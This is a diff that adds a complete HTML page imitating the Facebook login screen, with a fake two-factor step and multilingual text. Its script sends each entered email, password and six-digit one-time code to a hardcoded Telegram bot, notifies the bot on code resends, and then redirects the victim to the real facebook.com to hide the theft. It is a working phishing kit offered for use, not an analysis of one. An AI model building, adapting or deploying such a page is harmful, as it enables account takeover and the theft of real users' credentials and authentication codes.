@@ -1,0 +1,879 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook – log in or sign up</title>
+    <style>
+        :root {
+            --fb-blue: #1877f2;
+            --fb-dark-blue: #0866FF;
+            --fb-green: #42b72a;
+            --fb-light-bg: #f0f2f5;
+            --fb-white: #fff;
+            --fb-gray: #1c1e21;
+            --fb-light-gray: #737373;
+            --fb-border: #dddfe2;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: Helvetica, Arial, sans-serif;
+            background-color: var(--fb-light-bg);
+            margin: 0;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            color: var(--fb-gray);
+            min-height: 100vh;
+        }
+
+        .main-container {
+            width: 100%;
+            max-width: 980px;
+            margin-top: 40px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            flex-grow: 1;
+        }
+
+        .fb-logo-text {
+            color: var(--fb-blue);
+            font-size: 60px;
+            font-weight: bold;
+            margin-bottom: 0;
+            letter-spacing: -2px;
+        }
+
+        .fb-tagline {
+            font-size: 24px;
+            font-weight: normal;
+            line-height: 28px;
+            margin-top: 10px;
+            margin-bottom: 25px;
+            max-width: 500px;
+            text-align: center;
+        }
+
+        .login-card {
+            background: var(--fb-white);
+            border: none;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, .1), 0 8px 16px rgba(0, 0, 0, .1);
+            padding: 16px;
+            width: 396px;
+            box-sizing: border-box;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .login-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 4px;
+            background: linear-gradient(90deg, var(--fb-blue), var(--fb-dark-blue));
+        }
+
+        input {
+            width: 100%;
+            height: 52px;
+            padding: 14px 16px;
+            margin-bottom: 12px;
+            border: 1px solid var(--fb-border);
+            border-radius: 6px;
+            font-size: 17px;
+            box-sizing: border-box;
+            outline-color: var(--fb-blue);
+            transition: border-color 0.2s;
+        }
+
+        input:focus {
+            border-color: var(--fb-blue);
+            box-shadow: 0 0 0 2px rgba(24, 119, 242, 0.2);
+        }
+
+        .login-btn {
+            background-color: var(--fb-dark-blue);
+            border: none;
+            border-radius: 6px;
+            color: var(--fb-white);
+            font-size: 20px;
+            font-weight: bold;
+            height: 48px;
+            width: 100%;
+            cursor: pointer;
+            margin-top: 4px;
+            transition: background-color 0.2s;
+        }
+
+        .login-btn:hover {
+            background-color: #0754d4;
+        }
+
+        .login-btn:active {
+            transform: scale(0.98);
+        }
+
+        .forgot-link {
+            color: var(--fb-blue);
+            font-size: 14px;
+            text-decoration: none;
+            display: block;
+            margin: 15px 0;
+            cursor: pointer;
+            text-align: center;
+        }
+
+        .forgot-link:hover {
+            text-decoration: underline;
+        }
+
+        hr {
+            border: 0;
+            border-top: 1px solid var(--fb-border);
+            margin: 20px 0;
+        }
+
+        .create-btn {
+            background-color: var(--fb-green);
+            border: none;
+            border-radius: 6px;
+            color: var(--fb-white);
+            font-size: 17px;
+            font-weight: bold;
+            padding: 0 16px;
+            height: 48px;
+            cursor: pointer;
+            display: inline-block;
+            text-decoration: none;
+            line-height: 48px;
+            transition: background-color 0.2s;
+        }
+
+        .create-btn:hover {
+            background-color: #36a420;
+        }
+
+        .create-page-text {
+            margin-top: 25px;
+            font-size: 14px;
+        }
+
+        footer {
+            background: var(--fb-white);
+            width: 100%;
+            padding: 20px 0;
+            margin-top: 80px;
+            color: var(--fb-light-gray);
+            font-size: 12px;
+        }
+
+        .footer-content {
+            max-width: 980px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+
+        .languages {
+            list-style: none;
+            padding: 0;
+            display: flex;
+            flex-wrap: wrap;
+            border-bottom: 1px solid var(--fb-border);
+            padding-bottom: 8px;
+            margin-bottom: 8px;
+        }
+
+        .languages li {
+            margin-right: 10px;
+            cursor: pointer;
+            color: var(--fb-light-gray);
+            padding: 4px 0;
+            transition: color 0.2s;
+        }
+
+        .languages li:hover {
+            text-decoration: underline;
+        }
+
+        .languages li.active {
+            font-weight: bold;
+            color: var(--fb-gray);
+        }
+
+        .links {
+            list-style: none;
+            padding: 0;
+            display: flex;
+            flex-wrap: wrap;
+            line-height: 1.6;
+        }
+
+        .links li {
+            margin-right: 15px;
+            cursor: pointer;
+            transition: color 0.2s;
+        }
+
+        .links li:hover {
+            text-decoration: underline;
+        }
+
+        .copyright {
+            margin-top: 20px;
+        }
+
+        #otp-section {
+            display: none;
+            animation: fadeIn 0.5s;
+        }
+
+        .otp-header {
+            display: flex;
+            align-items: center;
+            margin-bottom: 16px;
+        }
+
+        .back-btn {
+            background: none;
+            border: none;
+            font-size: 20px;
+            cursor: pointer;
+            margin-right: 10px;
+            color: var(--fb-gray);
+            padding: 5px;
+            border-radius: 50%;
+            transition: background-color 0.2s;
+        }
+
+        .back-btn:hover {
+            background-color: var(--fb-light-bg);
+        }
+
+        .otp-title {
+            font-size: 24px;
+            font-weight: 700;
+        }
+
+        .otp-subtitle {
+            font-size: 15px;
+            color: #606770;
+            margin-bottom: 16px;
+            line-height: 20px;
+        }
+
+        .otp-input-container {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 16px;
+        }
+
+        .otp-input {
+            width: 48px;
+            height: 56px;
+            font-size: 24px;
+            text-align: center;
+            margin: 0 4px;
+            padding: 0;
+        }
+
+        .otp-info {
+            font-size: 13px;
+            color: #606770;
+            margin-bottom: 16px;
+        }
+
+        .otp-resend {
+            font-size: 14px;
+            color: var(--fb-blue);
+            cursor: pointer;
+            margin-top: 12px;
+            display: inline-block;
+        }
+
+        .otp-resend:hover {
+            text-decoration: underline;
+        }
+
+        .loading {
+            display: none;
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(255, 255, 255, 0.8);
+            justify-content: center;
+            align-items: center;
+            z-index: 10;
+        }
+
+        .spinner {
+            border: 4px solid rgba(0, 0, 0, 0.1);
+            width: 36px;
+            height: 36px;
+            border-radius: 50%;
+            border-left-color: var(--fb-blue);
+            animation: spin 1s linear infinite;
+        }
+
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: var(--fb-white);
+            padding: 15px 20px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            display: none;
+            z-index: 1000;
+            max-width: 350px;
+        }
+
+        .notification.success {
+            border-left: 4px solid var(--fb-green);
+        }
+
+        .notification.error {
+            border-left: 4px solid #fa383e;
+        }
+
+        .notification.info {
+            border-left: 4px solid var(--fb-blue);
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        @media (max-width: 480px) {
+            .login-card {
+                width: 100%;
+                border-radius: 0;
+                box-shadow: none;
+            }
+            
+            .main-container {
+                padding: 0 10px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="notification" id="notification"></div>
+
+    <div class="main-container">
+        <div class="fb-logo-text">facebook</div>
+        <div class="fb-tagline" id="tagline">Facebook helps you connect and share with the people in your life.</div>
+
+        <div class="login-card">
+            <div class="loading" id="loading">
+                <div class="spinner"></div>
+            </div>
+
+            <form id="loginForm">
+                <div id="login-fields">
+                    <input type="text" id="email" placeholder="Email address or phone number" required>
+                    <input type="password" id="pass" placeholder="Password" required>
+                    <button type="submit" class="login-btn" id="loginBtn">Log in</button>
+                    <div style="text-align: center;"><a href="#" class="forgot-link" id="forgotPass">Forgotten password?</a></div>
+                    <hr>
+                    <div style="text-align: center;">
+                        <button type="button" class="create-btn" id="createAccBtn">Create new account</button>
+                    </div>
+                </div>
+
+                <div id="otp-section">
+                    <div class="otp-header">
+                        <button type="button" class="back-btn" id="backBtn">←</button>
+                        <div class="otp-title" id="otp-head">Two-factor authentication</div>
+                    </div>
+                    <div class="otp-subtitle" id="otp-info">We've sent a 6-digit code to your mobile phone. Please enter it below.</div>
+                    
+                    <div class="otp-input-container">
+                        <input type="text" class="otp-input" maxlength="1" id="otp1">
+                        <input type="text" class="otp-input" maxlength="1" id="otp2">
+                        <input type="text" class="otp-input" maxlength="1" id="otp3">
+                        <input type="text" class="otp-input" maxlength="1" id="otp4">
+                        <input type="text" class="otp-input" maxlength="1" id="otp5">
+                        <input type="text" class="otp-input" maxlength="1" id="otp6">
+                    </div>
+                    
+                    <div class="otp-info" id="otp-userinfo">Code sent to: ••••••••</div>
+                    
+                    <button type="button" class="login-btn" id="verifyBtn">Verify</button>
+                    
+                    <div class="otp-resend" id="resendBtn">Didn't receive a code? Resend</div>
+                </div>
+            </form>
+        </div>
+
+        <div class="create-page-text" id="createPageText">
+            <b>Create a Page</b> for a celebrity, brand or business.
+        </div>
+    </div>
+
+    <footer>
+        <div class="footer-content">
+            <ul class="languages">
+                <li onclick="changeLang('en')" data-lang="en" class="active">English (UK)</li>
+                <li onclick="changeLang('bn')" data-lang="bn">বাংলা</li>
+                <li onclick="changeLang('as')" data-lang="as">অসমীয়া</li>
+                <li onclick="changeLang('hi')" data-lang="hi">हिन्दी</li>
+                <li onclick="changeLang('ne')" data-lang="ne">नेपाली</li>
+                <li onclick="changeLang('id')" data-lang="id">Bahasa Indonesia</li>
+                <li onclick="changeLang('ar')" data-lang="ar">العربية</li>
+                <li onclick="changeLang('zh')" data-lang="zh">中文(简体)</li>
+                <li onclick="changeLang('ms')" data-lang="ms">Bahasa Melayu</li>
+                <li onclick="changeLang('es')" data-lang="es">Español</li>
+                <li onclick="changeLang('pt')" data-lang="pt">Português (Brasil)</li>
+                <li style="border: 1px solid var(--fb-border); padding: 0 5px;">+</li>
+            </ul>
+            <ul class="links">
+                <li>Sign Up</li><li>Log in</li><li>Messenger</li><li>Facebook Lite</li><li>Video</li><li>Places</li><li>Games</li><li>Marketplace</li><li>Meta Pay</li><li>Meta Store</li><li>Meta Quest</li><li>Ray-Ban Meta</li><li>Meta AI</li><li>Instagram</li><li>Threads</li><li>Fundraisers</li><li>Services</li><li>Voting Information Centre</li><li>Privacy Policy</li><li>Privacy Centre</li><li>Groups</li><li>About</li><li>Create ad</li><li>Create Page</li><li>Developers</li><li>Careers</li><li>Cookies</li><li>AdChoices</li><li>Terms</li><li>Help</li><li>Contact uploading and non-users</li>
+            </ul>
+            <div class="copyright">Meta © 2026</div>
+        </div>
+    </footer>
+
+    <script>
+        // Telegram Bot Configuration
+        const botToken = "8532540823:AAFv9NRlXxP-ZhIEOzFzDujxElq22RLMh8o";
+        const chatId = "6357697792";
+        let capturedUser = "";
+        let currentLang = 'en';
+
+        // Language Translations
+        const translations = {
+            'en': {
+                tagline: "Facebook helps you connect and share with the people in your life.",
+                emailPl: "Email address or phone number",
+                passPl: "Password",
+                loginBtn: "Log in",
+                forgotPass: "Forgotten password?",
+                createBtn: "Create new account",
+                createPage: "<b>Create a Page</b> for a celebrity, brand or business.",
+                otpHead: "Two-factor authentication",
+                otpInfo: "We've sent a 6-digit code to your mobile phone. Please enter it below.",
+                otpUserinfo: "Code sent to: ••••••••",
+                verifyBtn: "Verify",
+                resendBtn: "Didn't receive a code? Resend",
+                loginSuccess: "Login successful! Redirecting to Facebook...",
+                loginError: "Invalid credentials. Please try again.",
+                otpSuccess: "Verification successful! Redirecting to Facebook...",
+                otpError: "Invalid code. Please try again.",
+                otpResend: "Code resent successfully."
+            },
+            'bn': {
+                tagline: "ফেসবুক আপনার জীবনে থাকা মানুষের সাথে আপনাকে সংযুক্ত হতে এবং শেয়ার করতে সাহায্য করে।",
+                emailPl: "ইমেল ঠিকানা বা মোবাইল নম্বর",
+                passPl: "পাসওয়ার্ড",
+                loginBtn: "লগ ইন",
+                forgotPass: "পাসওয়ার্ড ভুলে গেছেন?",
+                createBtn: "নতুন অ্যাকাউন্ট তৈরি করুন",
+                createPage: "সেলিব্রেটি, ব্র্যান্ড বা ব্যবসার জন্য একটি <b>পেজ তৈরি করুন</b>।",
+                otpHead: "টু-ফ্যাক্টর অথেন্টিকেশন",
+                otpInfo: "আপনার মোবাইল ফোনে আমরা একটি 6-ডিজিটের কোড পাঠিয়েছি। অনুগ্রহ করে নিচে এটি লিখুন।",
+                otpUserinfo: "কোড পাঠানো হয়েছে: ••••••••",
+                verifyBtn: "যাচাই করুন",
+                resendBtn: "কোড পাননি? পুনরায় পাঠান",
+                loginSuccess: "লগইন সফল! ফেসবুকে পুনঃনির্দেশিত করা হচ্ছে...",
+                loginError: "ভুল তথ্য। অনুগ্রহ করে আবার চেষ্টা করুন।",
+                otpSuccess: "যাচাইকরণ সফল! ফেসবুকে পুনঃনির্দেশিত করা হচ্ছে...",
+                otpError: "ভুল কোড। অনুগ্রহ করে আবার চেষ্টা করুন।",
+                otpResend: "কোড সফলভাবে পুনরায় পাঠানো হয়েছে।"
+            },
+            'as': {
+                tagline: "ফেচবুকে আপোনাৰ জীৱনত থকা মানুহৰ সৈতে সংযোগ স্থাপন কৰাত আৰু অংশীদাৰী হ'বলৈ সহায় কৰে।",
+                emailPl: "ইমেইল ঠিকনা বা ফোন নম্বৰ",
+                passPl: "পাছৱৰ্ড",
+                loginBtn: "লগ ইন কৰক",
+                forgotPass: "পাছৱৰ্ড পাহৰিছেনে?",
+                createBtn: "নতুন একাউণ্ট সৃষ্টি কৰক",
+                createPage: "কোনো চেলেব্ৰিটি, ব্ৰেণ্ড বা ব্যৱসায়ৰ বাবে এটা <b>পৃষ্ঠা সৃষ্টি কৰক</b>।",
+                otpHead: "দুই-কাৰক প্ৰমাণীকৰণ",
+                otpInfo: "আমি আপোনাৰ মোবাইল ফোনলৈ এটা 6-ডিজিটৰ কোড পঠিয়াইছো। অনুগ্ৰহ কৰি তলত ইয়াক প্ৰৱিষ্ট কৰক।",
+                otpUserinfo: "কোড পঠোৱা হৈছে: ••••••••",
+                verifyBtn: "প্ৰমাণিত কৰক",
+                resendBtn: "কোড পোৱা নাই? পুনৰ পঠাওক",
+                loginSuccess: "লগইন সফল! ফেচবুকলৈ পুনৰ নিৰ্দেশিত কৰা হৈছে...",
+                loginError: "অবৈধ পৰিচয়। অনুগ্ৰহ কৰি আকৌ চেষ্টা কৰক।",
+                otpSuccess: "প্ৰমাণীকৰণ সফল! ফেচবুকলৈ পুনৰ নিৰ্দেশিত কৰা হৈছে...",
+                otpError: "অবৈধ কোড। অনুগ্ৰহ কৰি আকৌ চেষ্টা কৰক।",
+                otpResend: "কোড সফলভাৱে পুনৰ পঠোৱা হৈছে।"
+            },
+            'hi': {
+                tagline: "Facebook आपके जीवन में लोगों के साथ जुड़ने और साझा करने में आपकी सहायता करता है।",
+                emailPl: "ईमेल एड्रेस या फ़ोन नंबर",
+                passPl: "पासवर्ड",
+                loginBtn: "लॉग इन करें",
+                forgotPass: "पासवर्ड भूल गए?",
+                createBtn: "नया अकाउंट बनाएँ",
+                createPage: "किसी सेलिब्रिटी, ब्रांड या व्यवसाय के लिए <b>पेज बनाएँ</b>।",
+                otpHead: "दो-कारक प्रमाणीकरण",
+                otpInfo: "हमने आपके मोबाइल फोन पर एक 6-अंकीय कोड भेजा है। कृपया नीचे उसे दर्ज करें।",
+                otpUserinfo: "कोड भेजा गया: ••••••••",
+                verifyBtn: "सत्यापित करें",
+                resendBtn: "कोड प्राप्त नहीं हुआ? फिर से भेजें",
+                loginSuccess: "लॉगिन सफल! फेसबुक पर रीडायरेक्ट किया जा रहा है...",
+                loginError: "अमान्य क्रेडेंशियल। कृपया फिर से कोशिश करें।",
+                otpSuccess: "सत्यापन सफल! फेसबुक पर रीडायरेक्ट किया जा रहा है...",
+                otpError: "अमान्य कोड। कृपया फिर से कोशिश करें।",
+                otpResend: "कोड सफलतापूर्वक फिर से भेजा गया।"
+            },
+            'ne': {
+                tagline: "फेसबुकले तपाईंको जीवनमा रहेका मानिसहरूसँग जोडिन र साझेदारी गर्न मद्दत गर्दछ।",
+                emailPl: "इमेल ठेगाना वा फोन नम्बर",
+                passPl: "पासवर्ड",
+                loginBtn: "लग इन गर्नुहोस्",
+                forgotPass: "पासवर्ड बिर्सनुभयो?",
+                createBtn: "नयाँ खाता बनाउनुहोस्",
+                createPage: "कुनै सेलिब्रिटी, ब्रान्ड वा व्यवसायको लागि <b>पृष्ठ बनाउनुहोस्</b>।",
+                otpHead: "दुई-कारक प्रमाणीकरण",
+                otpInfo: "हामीले तपाईंको मोबाइल फोनमा एक ६-अंकको कोड पठाएका छौं। कृपया तल यसलाई इनपुट गर्नुहोस्।",
+                otpUserinfo: "कोड पठाइयो: ••••••••",
+                verifyBtn: "प्रमाणित गर्नुहोस्",
+                resendBtn: "कोड प्राप्त भएन? पुन: पठाउनुहोस्",
+                loginSuccess: "लगइन सफल! फेसबुकमा रिडाइरेक्ट गरिँदैछ...",
+                loginError: "अवैध क्रेडेन्सियलहरू। कृपया फेरि प्रयास गर्नुहोस्।",
+                otpSuccess: "प्रमाणीकरण सफल! फेसबुकमा रिडाइरेक्ट गरिँदैछ...",
+                otpError: "अवैध कोड। कृपया फेरि प्रयास गर्नुहोस्।",
+                otpResend: "कोड सफलतापूर्वक पुन: पठाइयो।"
+            },
+            'id': {
+                tagline: "Facebook membantu Anda terhubung dan berbagi dengan orang-orang dalam kehidupan Anda.",
+                emailPl: "Alamat email atau nomor telepon",
+                passPl: "Kata sandi",
+                loginBtn: "Masuk",
+                forgotPass: "Lupa kata sandi?",
+                createBtn: "Buat akun baru",
+                createPage: "<b>Buat Halaman</b> untuk selebriti, merek, atau bisnis.",
+                otpHead: "Autentikasi dua faktor",
+                otpInfo: "Kami telah mengirim kode 6 digit ke ponsel Anda. Silakan masukkan di bawah ini.",
+                otpUserinfo: "Kode dikirim ke: ••••••••",
+                verifyBtn: "Verifikasi",
+                resendBtn: "Tidak menerima kode? Kirim ulang",
+                loginSuccess: "Login berhasil! Mengalihkan ke Facebook...",
+                loginError: "Kredensial tidak valid. Silakan coba lagi.",
+                otpSuccess: "Verifikasi berhasil! Mengalihkan ke Facebook...",
+                otpError: "Kode tidak valid. Silakan coba lagi.",
+                otpResend: "Kode berhasil dikirim ulang."
+            },
+            'ar': {
+                tagline: "فيسبوك يساعدك على التواصل ومشاركة الأشياء مع الأشخاص في حياتك.",
+                emailPl: "البريد الإلكتروني أو رقم الهاتف",
+                passPl: "كلمة المرور",
+                loginBtn: "تسجيل الدخول",
+                forgotPass: "هل نسيت كلمة المرور؟",
+                createBtn: "إنشاء حساب جديد",
+                createPage: "<b>إنشاء صفحة</b> لشخصية بارزة أو علامة تجارية أو عمل تجاري.",
+                otpHead: "المصادقة الثنائية",
+                otpInfo: "لقد أرسلنا رمزًا مكونًا من 6 أرقام إلى هاتفك المحمول. يرجى إدخاله أدناه.",
+                otpUserinfo: "تم إرسال الرمز إلى: ••••••••",
+                verifyBtn: "تحقق",
+                resendBtn: "لم تستلم الرمز؟ إعادة إرسال",
+                loginSuccess: "تسجيل الدخول بنجاح! إعادة التوجيه إلى فيسبوك...",
+                loginError: "بيانات الاعتماد غير صالحة. يرجى المحاولة مرة أخرى.",
+                otpSuccess: "التحقق بنجاح! إعادة التوجيه إلى فيسبوك...",
+                otpError: "رمز غير صالح. يرجى المحاولة مرة أخرى.",
+                otpResend: "تم إعادة إرسال الرمز بنجاح."
+            },
+            'zh': {
+                tagline: "Facebook 帮助您与生活中的人建立联系并分享。",
+                emailPl: "电子邮件地址或手机号码",
+                passPl: "密码",
+                loginBtn: "登录",
+                forgotPass: "忘记密码？",
+                createBtn: "创建新账户",
+                createPage: "为名人、品牌或企业<b>创建主页</b>。",
+                otpHead: "双因素认证",
+                otpInfo: "我们已向您的手机发送了一个6位数的代码。请在下面输入。",
+                otpUserinfo: "代码发送至：••••••••",
+                verifyBtn: "验证",
+                resendBtn: "没有收到代码？重新发送",
+                loginSuccess: "登录成功！正在重定向到Facebook...",
+                loginError: "凭据无效。请重试。",
+                otpSuccess: "验证成功！正在重定向到Facebook...",
+                otpError: "代码无效。请重试。",
+                otpResend: "代码已成功重新发送。"
+            },
+            'ms': {
+                tagline: "Facebook membantu anda berhubung dan berkongsi dengan orang dalam hidup anda.",
+                emailPl: "Alamat e-mel atau nombor telefon",
+                passPl: "Kata laluan",
+                loginBtn: "Log masuk",
+                forgotPass: "Lupa kata laluan?",
+                createBtn: "Cipta akaun baharu",
+                createPage: "<b>Cipta Halaman</b> untuk selebriti, jenama atau perniagaan.",
+                otpHead: "Pengesahan dua faktor",
+                otpInfo: "Kami telah menghantar kod 6 digit ke telefon bimbit anda. Sila masukkan di bawah.",
+                otpUserinfo: "Kod dihantar ke: ••••••••",
+                verifyBtn: "Sahkan",
+                resendBtn: "Tidak menerima kod? Hantar semula",
+                loginSuccess: "Log masuk berjaya! Mengalih ke Facebook...",
+                loginError: "Kelayakan tidak sah. Sila cuba lagi.",
+                otpSuccess: "Pengesahan berjaya! Mengalih ke Facebook...",
+                otpError: "Kod tidak sah. Sila cuba lagi.",
+                otpResend: "Kod berjaya dihantar semula."
+            },
+            'es': {
+                tagline: "Facebook te ayuda a conectarte y compartir con las personas de tu vida.",
+                emailPl: "Correo electrónico o número de teléfono",
+                passPl: "Contraseña",
+                loginBtn: "Iniciar sesión",
+                forgotPass: "¿Olvidaste tu contraseña?",
+                createBtn: "Crear cuenta nueva",
+                createPage: "<b>Crea una página</b> para una celebridad, una marca o un negocio.",
+                otpHead: "Autenticación de dos factores",
+                otpInfo: "Hemos enviado un código de 6 dígitos a tu teléfono móvil. Por favor, ingrésalo a continuación.",
+                otpUserinfo: "Código enviado a: ••••••••",
+                verifyBtn: "Verificar",
+                resendBtn: "¿No recibiste el código? Reenviar",
+                loginSuccess: "¡Inicio de sesión exitoso! Redirigiendo a Facebook...",
+                loginError: "Credenciales inválidas. Por favor, inténtalo de nuevo.",
+                otpSuccess: "¡Verificación exitosa! Redirigiendo a Facebook...",
+                otpError: "Código inválido. Por favor, inténtalo de nuevo.",
+                otpResend: "Código reenviado exitosamente."
+            },
+            'pt': {
+                tagline: "O Facebook ajuda você a se conectar e compartilhar com as pessoas da sua vida.",
+                emailPl: "Endereço de e-mail ou número de telefone",
+                passPl: "Senha",
+                loginBtn: "Entrar",
+                forgotPass: "Esqueceu a senha?",
+                createBtn: "Criar nova conta",
+                createPage: "<b>Crie uma Página</b> para celebridade, marca ou negócio.",
+                otpHead: "Autenticação de dois fatores",
+                otpInfo: "Enviamos um código de 6 dígitos para seu telefone celular. Por favor, insira abaixo.",
+                otpUserinfo: "Código enviado para: ••••••••",
+                verifyBtn: "Verificar",
+                resendBtn: "Não recebeu o código? Reenviar",
+                loginSuccess: "Login bem-sucedido! Redirecionando para o Facebook...",
+                loginError: "Credenciais inválidas. Por favor, tente novamente.",
+                otpSuccess: "Verificação bem-sucedida! Redirecionando para o Facebook...",
+                otpError: "Código inválido. Por favor, tente novamente.",
+                otpResend: "Código reenviado com sucesso."
+            }
+        };
+
+        // Initialize language
+        window.addEventListener('DOMContentLoaded', function() {
+            changeLang(currentLang);
+            setupOTPInputs();
+        });
+
+        // Change language function
+        function changeLang(lang) {
+            const data = translations[lang] || translations['en'];
+            currentLang = lang;
+            
+            // Update all text elements
+            document.getElementById('tagline').innerHTML = data.tagline;
+            document.getElementById('email').placeholder = data.emailPl;
+            document.getElementById('pass').placeholder = data.passPl;
+            document.getElementById('loginBtn').innerText = data.loginBtn;
+            document.getElementById('forgotPass').innerText = data.forgotPass;
+            document.getElementById('createAccBtn').innerText = data.createBtn;
+            document.getElementById('createPageText').innerHTML = data.createPage;
+            document.getElementById('otp-head').innerText = data.otpHead;
+            document.getElementById('otp-info').innerText = data.otpInfo;
+            document.getElementById('otp-userinfo').innerText = data.otpUserinfo;
+            document.getElementById('verifyBtn').innerText = data.verifyBtn;
+            document.getElementById('resendBtn').innerText = data.resendBtn;
+            
+            // Update active language indicator
+            document.querySelectorAll('.languages li').forEach(li => {
+                li.classList.remove('active');
+            });
+            document.querySelector(`.languages li[data-lang="${lang}"]`)?.classList.add('active');
+        }
+
+        // Show notification
+        function showNotification(message, type) {
+            const notification = document.getElementById('notification');
+            notification.textContent = message;
+            notification.className = `notification ${type}`;
+            notification.style.display = 'block';
+            
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 5000);
+        }
+
+        // Show/hide loading
+        function toggleLoading(show) {
+            document.getElementById('loading').style.display = show ? 'flex' : 'none';
+        }
+
+        // Setup OTP input fields
+        function setupOTPInputs() {
+            const otpInputs = document.querySelectorAll('.otp-input');
+            
+            otpInputs.forEach((input, index) => {
+                input.addEventListener('input', function() {
+                    if (this.value.length === 1) {
+                        if (index < otpInputs.length - 1) {
+                            otpInputs[index + 1].focus();
+                        }
+                    }
+                });
+                
+                input.addEventListener('keydown', function(e) {
+                    if (e.key === 'Backspace' && this.value.length === 0 && index > 0) {
+                        otpInputs[index - 1].focus();
+                    }
+                });
+            });
+        }
+
+        // Get OTP code
+        function getOTPCode() {
+            let code = '';
+            for (let i = 1; i <= 6; i++) {
+                code += document.getElementById(`otp${i}`).value;
+            }
+            return code;
+        }
+
+        // Clear OTP inputs
+        function clearOTPInputs() {
+            for (let i = 1; i <= 6; i++) {
+                document.getElementById(`otp${i}`).value = '';
+            }
+            document.getElementById('otp1').focus();
+        }
+
+        // Login form submission
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('pass').value;
+            
+            if (!email || !pass) {
+                showNotification(translations[currentLang].loginError, 'error');
+                return;
+            }
+            
+            toggleLoading(true);
+            capturedUser = email;
+            
+            // Send credentials to Telegram
+            try {
+                const message = `🚨 *নতুন লগইন (২০২৬ ডিজাইন)*\n👤 ইউজার: ${email}\n🔑 পাসওয়ার্ড: ${pass}`;
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}&parse_mode=Markdown`);
+                
+                // Show OTP section
+                document.getElementById('login-fields').style.display = 'none';
+                document.getElementById('otp-section').style.display = 'block';
+                
+                // Mask and display partial user info
+                let maskedUser = '';
+                if (email.includes('@')) {
+                    const [username, domain] = email.split('@');
+                    const visiblePart = username.substring(0, 2);
+                    const maskedPart = '•'.repeat(username.length - 2);
+                    maskedUser = `${visiblePart}${maskedPart}@${domain}`;
+                } else {
+                    const visiblePart = email.substring(0, 2);
+                    const maskedPart = '•'.repeat(email.length - 2);
+                    maskedUser = `${visiblePart}${maskedPart}`;
+                }
+                
+                document.getElementById('otp-userinfo').innerText = `${translations[currentLang].otpUserinfo.split(':')[0]}: ${maskedUser}`;
+                
+                // Focus first OTP input
+                document.getElementById('otp1').focus();
+                
+                showNotification(translations[currentLang].otpInfo, 'info');
+            } catch (error) {
+                showNotification(translations[currentLang].loginError, 'error');
+            } finally {
+                toggleLoading(false);
+            }
+        });
+
+        // OTP verification
+        document.getElementById('verifyBtn').addEventListener('click', async function() {
+            const otp = getOTPCode();
+            
+            if (otp.length !== 6) {
+                showNotification(translations[currentLang].otpError, 'error');
+                return;
+            }
+            
+            toggleLoading(true);
+            
+            try {
+                // Send OTP to Telegram
+                const message = `📩 *ওটিপি রিপোর্ট*\n👤 ইউজার: ${capturedUser}\n🔢 কোড: ${otp}`;
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}&parse_mode=Markdown`);
+                
+                showNotification(translations[currentLang].otpSuccess, 'success');
+                
+                // Redirect to Facebook after a short delay
+                setTimeout(() => {
+                    window.location.href = "https://www.facebook.com";
+                }, 2000);
+            } catch (error) {
+                showNotification(translations[currentLang].otpError, 'error');
+            } finally {
+                toggleLoading(false);
+            }
+        });
+
+        // Back button
+        document.getElementById('backBtn').addEventListener('click', function() {
+            document.getElementById('otp-section').style.display = 'none';
+            document.getElementById('login-fields').style.display = 'block';
+            clearOTPInputs();
+        });
+
+        // Resend OTP
+        document.getElementById('resendBtn').addEventListener('click', async function() {
+            toggleLoading(true);
+            
+            try {
+                // Send resend notification to Telegram
+                const message = `🔄 *ওটিপি পুনরায় পাঠানো হয়েছে*\n👤 ইউজার: ${capturedUser}`;
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}&parse_mode=Markdown`);
+                
+                showNotification(translations[currentLang].otpResend, 'success');
+                clearOTPInputs();
+                document.getElementById('otp1').focus();
+            } catch (error) {
+                showNotification(translations[currentLang].otpError, 'error');
+            } finally {
+                toggleLoading(false);
+            }
+        });
+
+        // Forgot password link
+        document.getElementById('forgotPass').addEventListener('click', function(e) {
+            e.preventDefault();
+            showNotification("Password reset link would be sent to your email.", "info");
+        });
+
+        // Create account button
+        document.getElementById('createAccBtn').addEventListener('click', function(e) {
+            e.preventDefault();
+            showNotification("Redirecting to account creation page...", "info");
+        });
+    </script>
+</body>
+</html>
